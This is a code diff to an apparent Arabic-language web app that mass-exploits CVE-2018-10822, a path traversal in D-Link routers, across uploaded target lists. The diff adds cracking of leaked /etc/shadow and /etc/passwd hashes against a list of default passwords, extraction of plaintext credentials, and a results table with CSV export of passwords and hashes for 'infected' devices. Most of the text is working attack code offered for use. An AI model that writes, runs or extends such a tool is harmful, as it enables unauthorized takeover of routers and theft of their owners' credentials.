@@ -41,6 +41,30 @@ COMMON_PASSWORDS = ["", "admin", "password", "123456", "admin123", "root", "toor
     "changeme", "passw0rd", "P@ssw0rd", "qwerty", "letmein", "welcome",
     "12345678", "1234567890", "123456789", "dwr-921", "DWR-921", "dwr921"]
 
+
+
+def _try_crack_hash(h, htype):
+    """يكسر هاش بكلمات المرور الشائعة — يدعم md5/sha1/sha256 و crypt."""
+    if not h or not htype: return ""
+    # Plain hashes (hex)
+    if htype == "md5":
+        for pwd in COMMON_PASSWORDS:
+            if hashlib.md5(pwd.encode()).hexdigest() == h.lower(): return pwd
+    elif htype == "sha1":
+        for pwd in COMMON_PASSWORDS:
+            if hashlib.sha1(pwd.encode()).hexdigest() == h.lower(): return pwd
+    elif htype == "sha256":
+        for pwd in COMMON_PASSWORDS:
+            if hashlib.sha256(pwd.encode()).hexdigest() == h.lower(): return pwd
+    # Crypt hashes (md5crypt $1$, sha256crypt $5$, sha512crypt $6$)
+    elif htype in ("md5crypt", "sha256crypt", "sha512crypt"):
+        try:
+            for pwd in COMMON_PASSWORDS:
+                if crypt.crypt(pwd, h) == h: return pwd
+        except (ImportError, OSError, ValueError):
+            pass
+    return ""
+
 def _dl_session(host, port, timeout=8):
     s = requests.Session()
     ad = HTTPAdapter(max_retries=Retry(total=1, connect=1, read=1, backoff_factor=0.3))
@@ -160,7 +184,12 @@ def _analyze_leaked(res, fpath, txt, host, port, timeout):
             res["username"] = user
             res["hash"] = h
             res["hash_type"] = _detect_hash(h)
-            res["source"] = (res["source"] + " + shadow hash") if res["source"] else f"CVE-2018-10822 (shadow: {user})"
+            cracked = _try_crack_hash(h, res["hash_type"])
+            if cracked:
+                res["password"] = cracked
+                res["source"] = f"CVE-2018-10822 (shadow: {user}, CRACKED)"
+            else:
+                res["source"] = f"CVE-2018-10822 (shadow: {user}, hash uncracked)"
             return
     # Passwd — check for empty password or hash
     if fpath == "/etc/passwd":
@@ -169,12 +198,25 @@ def _analyze_leaked(res, fpath, txt, host, port, timeout):
             if not res["username"]: res["username"] = user
             if pwf == "":
                 res["password"] = ""
-                res["source"] = f"CVE-2018-10822 (empty password in passwd: {user})"
+                res["source"] = f"CVE-2018-10822 (passwd empty pw: {user})"
                 res["vulnerable"] = True
+            elif pwf == "x" or pwf == "*":
+                # hash in /etc/shadow (modern systems) — لا شيء هنا
+                pass
             elif pwf.startswith("$"):
                 res["hash"] = pwf
                 res["hash_type"] = _detect_hash(pwf)
-                res["source"] = f"CVE-2018-10822 (hash in passwd: {user})"
+                cracked = _try_crack_hash(pwf, res["hash_type"])
+                if cracked:
+                    res["password"] = cracked
+                    res["source"] = f"CVE-2018-10822 (passwd {user}, CRACKED)"
+                else:
+                    res["source"] = f"CVE-2018-10822 (passwd {user}, hash uncracked)"
+            elif pwf and not pwf.startswith("!"):
+                # كلمة مرور نصية مباشرة (نادر لكن بعض الفيرموير)
+                res["password"] = pwf
+                res["source"] = f"CVE-2018-10822 (passwd {user}, plaintext)"
+                res["vulnerable"] = True
             return
     # Config — try to extract
     creds = _extract_creds_from_config(txt)
@@ -193,7 +235,12 @@ def _analyze_leaked(res, fpath, txt, host, port, timeout):
     for m in re.finditer(r'[\'"]?([\$][1256][\$][^\'"\s]+)[\'"]?', txt):
         h = m.group(1)
         res["hash"] = h; res["hash_type"] = _detect_hash(h)
-        res["source"] = (res["source"] + f" + hash ({fpath})") if res["source"] else f"CVE-2018-10822 (hash in {fpath})"
+        cracked = _try_crack_hash(h, res["hash_type"])
+        if cracked:
+            res["password"] = cracked
+            res["source"] = f"CVE-2018-10822 ({fpath}, CRACKED)"
+        else:
+            res["source"] = f"CVE-2018-10822 ({fpath}, hash uncracked)"
         return
     # Plain MD5
     for m in re.finditer(r'(?:password|passwd|pass)\s*[:=]\s*[\'"]?([a-fA-F0-9]{32})[\'"]?', txt, re.I):
@@ -283,11 +330,14 @@ def _scan_target(host, port, timeout=8):
         except Exception: pass
 
     # Reason
-    if not res["vulnerable"]: res["reason"] = "No known vulnerability matched"
+    if not res["vulnerable"]:
+        res["reason"] = "No known vulnerability matched"
+    elif res["password"]:
+        res["reason"] = "Password found" + (" (cracked)" if res["hash"] else " (plaintext)")
+    elif res["hash"]:
+        res["reason"] = f"Hash only ({res['hash_type']}) — not in common list. Use hashcat/john offline: hash={res['hash'][:40]}..."
     elif res["vulnerable"] and not (res["password"] or res["hash"]):
-        res["reason"] = f"Vulnerable (traversal: {files_read} files) but no password in config — files: {list(res['leaks'].keys())}"
-    elif res["hash"] and not res["password"]:
-        res["reason"] = f"Hash captured ({res['hash_type']}) — crack offline"
+        res["reason"] = f"Traversal works ({files_read} files) but no creds extracted — files: {list(res['leaks'].keys())}"
     return res
 
 
@@ -640,7 +690,7 @@ input,button,textarea{font-family:inherit}input[type=text],input[type=number],in
 </div>
 <a id="luciDownloadLink" class="download-link" href="#">📥 تحميل النتائج (CSV)</a>
 <div class="table-container"><table id="luciResultsTable">
-<thead><tr><th>#</th><th>الهدف</th><th>الموديل</th><th>الفيرموير</th><th>المستخدم</th><th>كلمة المرور</th><th>الثغرة</th><th>الحالة</th></tr></thead>
+<thead><tr><th>#</th><th>الهدف</th><th>الموديل</th><th>الفيرموير</th><th>المستخدم</th><th>كلمة المرور</th><th>Hash</th><th>الثغرة</th><th>الحالة</th></tr></thead>
 <tbody></tbody></table></div></div>
 <div id="luciHistory" style="display:none;margin-top:20px;">
 <h3 style="color:var(--muted);font-size:13px;margin-bottom:8px;">📜 سجل العمليات</h3>
@@ -682,7 +732,8 @@ document.addEventListener('DOMContentLoaded',()=>{loadDlinkHistory();const s=loc
 const luciForm=document.getElementById('luciForm'),luciStatus=document.getElementById('luciStatus'),luciResultsContainer=document.getElementById('luciResultsContainer');
 let currentLuciJob=null,luciPollTimer=null;
 luciForm.addEventListener('submit',async e=>{e.preventDefault();const btn=document.getElementById('luciBtn');btn.disabled=true;luciStatus.style.display='block';luciStatus.textContent='📤 جاري الرفع...';const fd=new FormData();fd.append('file',document.getElementById('luci_file').files[0]);fd.append('timeout',document.getElementById('luci_timeout').value);try{const r=await fetch('/start-luci',{method:'POST',body:fd});const d=await r.json();if(!r.ok)throw new Error(d.detail||'خطأ');currentLuciJob=d.job_id;localStorage.setItem('luciJob',d.job_id);luciStatus.textContent='✅ بدأ الفحص ('+d.total+' هدف)';luciResultsContainer.style.display='block';luciPollTimer=setInterval(fetchLuciStatus,2000);}catch(err){luciStatus.textContent='❌ '+err.message;btn.disabled=false;}});
-async function fetchLuciStatus(){if(!currentLuciJob)return;try{const r=await fetch('/status-luci/'+currentLuciJob);const d=await r.json();if(d.detail){clearInterval(luciPollTimer);return;}const pct=d.total?Math.round(d.done/d.total*100):0;document.getElementById('luciProgressBar').style.width=pct+'%';document.getElementById('luciProgressText').textContent=d.done+' / '+d.total+' ('+pct+'%) — '+d.status;const tb=document.querySelector('#luciResultsTable tbody');tb.innerHTML='';let sc=0;d.results.slice().reverse().forEach((x,i)=>{if(x.vulnerable)sc++;let b=x.vulnerable?'<span class="badge badge-success">مصاب</span>':'<span class="badge badge-fail">سليم</span>';tb.innerHTML+='<tr><td>'+(d.results.length-i)+'</td><td dir="ltr">'+x.target+'</td><td dir="ltr">'+(x.model||'-')+'</td><td dir="ltr">'+(x.firmware||'-')+'</td><td dir="ltr">'+(x.username||'-')+'</td><td dir="ltr" style="color:#34d399;font-weight:700">'+(x.password||'-')+'</td><td dir="ltr" style="font-size:11px">'+(x.source||'-')+'</td><td>'+b+'</td></tr>';});document.getElementById('luciSuccessBadge').textContent='✅ مصاب: '+sc;document.getElementById('luciFailBadge').textContent='❌ سليم: '+((d.done||0)-sc);document.getElementById('luciTotalBadge').textContent='📊 الإجمالي: '+(d.total||0);if(sc>0){const dl=document.getElementById('luciDownloadLink');dl.style.display='block';dl.href='/download-luci/'+currentLuciJob;}if(['completed','error','stopped'].includes(d.status)){clearInterval(luciPollTimer);luciPollTimer=null;document.getElementById('luciBtn').disabled=false;loadLuciHistory();}}catch(e){console.error(e);}}
+async function fetchLuciStatus(){if(!currentLuciJob)return;try{const r=await fetch('/status-luci/'+currentLuciJob);const d=await r.json();if(d.detail){clearInterval(luciPollTimer);return;}const pct=d.total?Math.round(d.done/d.total*100):0;document.getElementById('luciProgressBar').style.width=pct+'%';document.getElementById('luciProgressText').textContent=d.done+' / '+d.total+' ('+pct+'%) — '+d.status;const tb=document.querySelector('#luciResultsTable tbody');tb.innerHTML='';let sc=0;d.results.slice().reverse().forEach((x,i)=>{if(x.vulnerable)sc++;let b=x.vulnerable?'<span class="badge badge-success">مصاب</span>':'<span class="badge badge-fail">سليم</span>';var pwdCell = x.password ? '<span style="color:#34d399;font-weight:700">'+x.password+'</span>' : (x.hash ? '<span style="color:#f59e0b;font-size:10px">[hash]</span>' : '-');
+tb.innerHTML+='<tr><td>'+(d.results.length-i)+'</td><td dir="ltr">'+x.target+'</td><td dir="ltr">'+(x.model||'-')+'</td><td dir="ltr">'+(x.firmware||'-')+'</td><td dir="ltr">'+(x.username||'-')+'</td><td dir="ltr">'+pwdCell+'</td><td dir="ltr" style="font-size:9px;color:#a78bfa;max-width:120px;overflow:hidden;text-overflow:ellipsis">'+(x.hash||'-')+'</td><td dir="ltr" style="font-size:10px">'+(x.source||'-')+'</td><td>'+b+'</td></tr>';});document.getElementById('luciSuccessBadge').textContent='✅ مصاب: '+sc;document.getElementById('luciFailBadge').textContent='❌ سليم: '+((d.done||0)-sc);document.getElementById('luciTotalBadge').textContent='📊 الإجمالي: '+(d.total||0);if(sc>0){const dl=document.getElementById('luciDownloadLink');dl.style.display='block';dl.href='/download-luci/'+currentLuciJob;}if(['completed','error','stopped'].includes(d.status)){clearInterval(luciPollTimer);luciPollTimer=null;document.getElementById('luciBtn').disabled=false;loadLuciHistory();}}catch(e){console.error(e);}}
 async function loadLuciHistory(){try{const r=await fetch('/luci-jobs');const d=await r.json();const el=document.getElementById('luciHistory');const tb=document.querySelector('#luciHistoryTable tbody');if(!d.jobs||!d.jobs.length){el.style.display='none';return;}el.style.display='block';tb.innerHTML='';d.jobs.slice(0,15).forEach(j=>{const dt=new Date(j.created_at||Date.now()).toLocaleString('ar-EG');const btn='<button data-jobid="'+j.job_id+'" data-jobtype="luci" style="padding:4px 12px;font-size:11px;background:rgba(139,92,246,.2);border:1px solid #8b5cf6;color:#a78bfa;border-radius:6px;cursor:pointer;">عرض</button>';tb.innerHTML+='<tr><td style="font-size:11px">'+dt+'</td><td>'+j.status+'</td><td>'+j.success_count+'/'+j.total+'</td><td>'+j.done+'/'+j.total+'</td><td>'+btn+'</td></tr>';});}catch(e){console.error(e);}}
 function viewLuciJob(id){currentLuciJob=id;localStorage.setItem('luciJob',id);document.getElementById('luciResultsContainer').style.display='block';fetchLuciStatus();if(!luciPollTimer)luciPollTimer=setInterval(fetchLuciStatus,2000);}
 document.addEventListener('DOMContentLoaded',()=>{loadLuciHistory();const s=localStorage.getItem('luciJob');if(s){currentLuciJob=s;document.getElementById('luciResultsContainer').style.display='block';fetchLuciStatus();luciPollTimer=setInterval(fetchLuciStatus,2000);}setInterval(loadLuciHistory,30000);});
